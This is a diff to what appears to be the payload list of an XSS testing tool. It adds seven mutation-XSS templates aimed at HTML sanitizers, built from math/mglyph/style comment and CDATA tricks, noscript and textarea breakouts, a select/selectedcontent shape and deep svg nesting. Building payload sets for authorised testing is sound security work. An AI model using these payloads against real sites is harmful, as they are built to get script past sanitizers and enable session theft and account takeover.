@@ -136,6 +136,15 @@ DEFAULT_PAYLOADS: Dict[str, List[str]] = {
         "<iframe srcdoc=\"<script>{m}</script>\">",
         "<video><source onerror=\"{m}\"></video>",
         "<math><mtext><table><mglyph><style><img src=x onerror=\"{m}\">",
+        # --- Mutation XSS (mXSS): parser-mutation shapes that only execute
+        # after a sanitizer serialize/reparse round-trip (Heyes/Bentkowski). ---
+        "<math><mtext><table><mglyph><style><!--</style><img title=\"--><img src=x onerror={m}>\">",
+        "<math><mtext><table><mglyph><style><![CDATA[</style><img title=\"]]></mglyph><img src=x onerror={m}>\">",
+        "<svg><p><style><img src=x onerror=\"{m}\"></style></p></svg>",
+        "<noscript><p title=\"</noscript><img src=x onerror=\"{m}\">",
+        "<textarea><p title=\"</textarea><img src=x onerror=\"{m}\">",
+        "<select><button><selectedcontent></selectedcontent></button><option selected><img src=x onerror=\"{m}\">x</option></select>",
+        "<svg>" * 600 + "<style><img src=x onerror=\"{m}\">",
     ],
     "attr_double": [
         "\" onmouseover=\"{m}\" x=\"",
